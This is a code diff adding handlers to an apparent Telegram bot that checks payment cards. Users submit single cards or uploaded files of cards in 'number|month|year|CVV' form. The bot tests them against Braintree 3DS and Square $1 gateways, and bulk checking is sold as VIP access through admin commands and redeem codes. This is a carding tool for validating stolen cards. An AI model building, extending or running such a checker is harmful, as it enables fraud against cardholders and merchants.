+@bot.callback_query_handler(func=lambda call: call.data == "check_panel")
+async def check_panel_cb(call):
+    try: await bot.answer_callback_query(call.id)
+    except Exception: pass
+    text = premium_emoji("💳 Choose check type:")
+    rows = [
+        [{"text": "Square 1$", "callback_data": "check_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
+        [{"text": "Back", "callback_data": "back_start", "style": "danger"}],
+    ]
+    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(rows))
+    except Exception: pass
+
+@bot.callback_query_handler(func=lambda call: call.data == "check_square")
+async def check_square_cb(call):
+    try: await bot.answer_callback_query(call.id)
+    except Exception: pass
+    try: await bot.edit_message_text(premium_emoji("🧪 To check a card, type:\n<code>/sq [card]</code>\n\nExample:\n<code>/sq 5405344138117744|05|2027|775</code>"), call.message.chat.id, call.message.message_id)
+    except Exception: pass
+
+@bot.callback_query_handler(func=lambda call: call.data.startswith("stop_mass_"))
+async def stop_mass_callback(call):
+    try: await bot.answer_callback_query(call.id, "🛑 Stopping...")
+    except Exception: pass
+    try:
+        uid = int(call.data.split("_")[2])
+        stop_users[uid] = True
+    except Exception: pass
+
+# ==================== File Upload & Gateway Callback ====================
+def can_user_check(uid, mode="file"):
+    if uid in ADMINS: return True
+    if is_banned(uid): return False
+    if uid in VIP_USERS and VIP_USERS[uid] > time.time(): return True
+    return mode == "single"
+
+@bot.message_handler(content_types=['document'])
+async def handle_file_panel(message):
+    if banned_guard(message): return
+    uid = message.from_user.id
+    chat_id = message.chat.id
+    ALL_USERS.add(uid)
+    if not can_user_check(uid, "file"):
+        await bot.reply_to(message, premium_emoji("❌ This feature is only for VIP subscribers.")); return
+    try:
+        fp = await _download_doc(message)
+        with open(fp, 'r', encoding='utf-8', errors='ignore') as f:
+            lines = f.readlines()
+        count = 0
+        for line in lines: count += len(extract_cards_from_text(line))
+        if uid not in ADMINS and uid in VIP_USERS and VIP_USERS[uid] > time.time():
+            if count > VIP_FILE_LIMIT:
+                await bot.reply_to(message, premium_emoji(f"❌ Max {VIP_FILE_LIMIT} cards for VIP!\n📊 Your file: {count}"))
+                try: os.remove(fp)
+                except Exception: pass
+                return
+        pending_files[uid] = {"file_path": fp, "chat_id": chat_id, "ts": time.time()}
+        rows = [
+            [{"text": "Braintree 3DS", "callback_data": "gateway_braintree", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
+            [{"text": "Square 1$", "callback_data": "gateway_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
+        ]
+        await bot.reply_to(message, premium_emoji(f"📁 File Received!\n💳 Cards: {count}\n\nChoose gateway:"), reply_markup=kb(rows))
+    except Exception as e:
+        await bot.reply_to(message, premium_emoji(f"❌ Error: {e}"))
+
+@bot.callback_query_handler(func=lambda call: call.data.startswith("gateway_"))
+async def gateway_callback(call):
+    try: await bot.answer_callback_query(call.id)
+    except Exception: pass
+    uid = call.from_user.id
+    gtype = call.data.split("_")[1]
+    if uid not in pending_files:
+        try: await bot.edit_message_text(premium_emoji("❌ File expired."), call.message.chat.id, call.message.message_id)
+        except Exception: pass
+        return
+    if not can_user_check(uid, "file"):
+        try: await bot.edit_message_text(premium_emoji("❌ This feature is only for VIP subscribers."), call.message.chat.id, call.message.message_id)
+        except Exception: pass
+        return
+    un = call.from_user.username or call.from_user.first_name or "Unknown"
+    fp = pending_files[uid]["file_path"]
+    chat_id = pending_files[uid]["chat_id"]
+    try: await bot.edit_message_text(premium_emoji(f"✅ {gtype.upper()} selected! Processing..."), call.message.chat.id, call.message.message_id)
+    except Exception: pass
+    gm = {"braintree": "Braintree 3DS", "square": "Square 1$"}
+    gname = gm.get(gtype, "Unknown")
+    try:
+        if gtype == "braintree": await process_braintree_file(fp, chat_id, gname, un)
+        elif gtype == "square": await process_square_file(fp, chat_id, gname, un)
+    except Exception as e:
+        try: await bot.send_message(chat_id, premium_emoji(f"❌ Processing error: {e}"))
+        except Exception: pass
+    pending_files.pop(uid, None)
+
+# ==================== Admin ====================
+def _is_admin(msg): return msg.from_user.id in ADMINS
+
+@bot.message_handler(commands=['set_session'])
+async def set_session_cmd(message):
+    if not _is_admin(message): return
+    parts = message.text.split(maxsplit=1)
+    if len(parts) < 2:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/set_session [string]</code>")); return
+    s = parts[1].strip()
+    try: StringSession(s)
+    except Exception as e:
+        await bot.reply_to(message, premium_emoji(f"❌ Invalid session: {e}")); return
+    msg = await bot.reply_to(message, premium_emoji("🔄 Saving and reconnecting..."))
+    try:
+        ok = await reload_telethon(s)
+        if ok: await bot.edit_message_text(premium_emoji("✅ Session saved. Telethon is now live."), message.chat.id, msg.message_id)
+        else: await bot.edit_message_text(premium_emoji("⚠️ Session saved but Telethon failed to connect."), message.chat.id, msg.message_id)
+    except Exception as e:
+        await bot.edit_message_text(premium_emoji(f"❌ Error: {e}"), message.chat.id, msg.message_id)
+
+@bot.message_handler(commands=['set_square'])
+async def set_square_cmd(message):
+    if not _is_admin(message): return
+    parts = message.text.split(maxsplit=1)
+    if len(parts) < 2:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/set_square [url]</code>")); return
+    url = parts[1].strip()
+    if not url.startswith("http"):
+        await bot.reply_to(message, premium_emoji("❌ Must be a URL.")); return
+    _save_square_url(url)
+    await bot.reply_to(message, premium_emoji(f"✅ Square URL saved:\n<code>{url}</code>"))
+
+@bot.message_handler(commands=['show_square'])
+async def show_square_cmd(message):
+    if not _is_admin(message): return
+    url = _load_square_url()
+    await bot.reply_to(message, premium_emoji(f"🧪 Current Square URL:\n<code>{url}</code>"))
+
+@bot.message_handler(commands=['ban_user'])
+async def ban_user(message):
+    if not _is_admin(message): return
+    args = message.text.split()[1:]
+    if not args:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/ban_user [id or @username]</code>")); return
+    target, err = await resolve_target_user(message, args[0])
+    if not target:
+        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {err}")); return
+    if target == message.from_user.id:
+        await bot.reply_to(message, premium_emoji("❌ You cannot ban yourself.")); return
+    add_ban(target)
+    await bot.reply_to(message, premium_emoji(f"✅ User <code>{target}</code> banned."))
+    try:
+        await bot.send_message(target, premium_emoji(BAN_REPLY_TEXT))
+    except Exception:
+        pass
+
+@bot.message_handler(commands=['unban_user'])
+async def unban_user(message):
+    if not _is_admin(message): return
+    args = message.text.split()[1:]
+    if not args:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/unban_user [id or @username]</code>")); return
+    target, err = await resolve_target_user(message, args[0])
+    if not target:
+        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {err}")); return
+    if not is_banned(target):
+        await bot.reply_to(message, premium_emoji("❌ This user is not banned.")); return
+    remove_ban(target)
+    await bot.reply_to(message, premium_emoji(f"✅ User <code>{target}</code> unbanned."))
+    try:
+        await bot.send_message(target, premium_emoji("✅ You have been unbanned."))
+    except Exception:
+        pass
+
+@bot.message_handler(commands=['addprm'])
+async def add_prm(message):
+    if not _is_admin(message): return
+    args = message.text.split()[1:]
+    if len(args) < 2:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/addprm [id or @username] [days]</code>")); return
+    target, err = await resolve_target_user(message, args[0])
+    if not target:
+        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {err}")); return
+    try:
+        days = int(args[1])
+        if days <= 0: raise ValueError
+    except Exception:
+        await bot.reply_to(message, premium_emoji("❌ Invalid number of days.")); return
+    VIP_USERS[target] = int(time.time()) + days * 86400
+    await bot.reply_to(message, premium_emoji(f"✅ VIP added for <code>{target}</code> for <code>{days}</code> days."))
+
+@bot.message_handler(commands=['rmprm'])
+async def remove_prm(message):
+    if not _is_admin(message): return
+    args = message.text.split()[1:]
+    if not args:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/rmprm [id or @username]</code>")); return
+    target, err = await resolve_target_user(message, args[0])
+    if not target:
+        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {err}")); return
+    VIP_USERS.pop(target, None)
+    await bot.reply_to(message, premium_emoji(f"✅ VIP removed for <code>{target}</code>. User is now free."))
+
+@bot.message_handler(commands=['wafa'])
+async def wafa_command(message):
+    if not _is_admin(message): return
+    args = message.text.split()[1:]
+    if len(args) < 2:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/wafa [days] [max_users]</code>")); return
+    try:
+        duration, max_users = int(args[0]), int(args[1])
+        code = "WAFA-" + "-".join("".join(random.choices(string.ascii_uppercase + string.digits, k=4)) for _ in range(3))
+        CODES[code] = {"duration": duration, "max_users": max_users, "used": 0, "created": time.time()}
+        await bot.reply_to(message, premium_emoji(f"💰 Code: <code>{code}</code>\n⏱ Duration: <code>{duration}</code> days\n👥 Max users: <code>{max_users}</code>"))
+    except Exception:
+        await bot.reply_to(message, premium_emoji("❌ Invalid arguments."))
+
+@bot.message_handler(commands=['code'])
+async def code_command(message):
+    if banned_guard(message): return
+    args = message.text.split()[1:]
+    if not args:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/code [key]</code>")); return
+    code = args[0].upper()
+    if code not in CODES:
+        await bot.reply_to(message, premium_emoji("❌ Invalid code.")); return
+    cd = CODES[code]
+    if cd["used"] >= cd["max_users"]:
+        await bot.reply_to(message, premium_emoji("❌ This code has reached its maximum uses.")); return
+    if message.from_user.id in VIP_USERS and VIP_USERS[message.from_user.id] > time.time():
+        await bot.reply_to(message, premium_emoji("❌ You already have an active VIP subscription.")); return
+    VIP_USERS[message.from_user.id] = int(time.time()) + cd["duration"] * 86400
+    cd["used"] += 1
+    await bot.reply_to(message, premium_emoji(f"🚀 VIP activated for <code>{cd['duration']}</code> days."))
+
+# ==================== Cleanup ====================
+async def cleanup_task():
+    while True:
+        await asyncio.sleep(300)
+        now = time.time()
+        for uid, e in list(pending_files.items()):
+            if now - e.get("ts", 0) > 1800:
+                try: os.remove(e["file_path"])
+                except Exception: pass
+                pending_files.pop(uid, None)
+        for k, e in list(FL_STORAGE.items()):
+            try:
+                ts = int(k.split("_")[1])
+                if now - ts > 3600:
+                    try: os.remove(e["fp"])
+                    except Exception: pass
+                    FL_STORAGE.pop(k, None)
+            except Exception: pass
+
+# ==================== Main ====================
+async def main():
+    await init_telethon()
+    asyncio.create_task(cleanup_task())
+    print("🚀 Bot Started!")
+    await bot.infinity_polling()
 
 if __name__ == "__main__":
     asyncio.run(main())
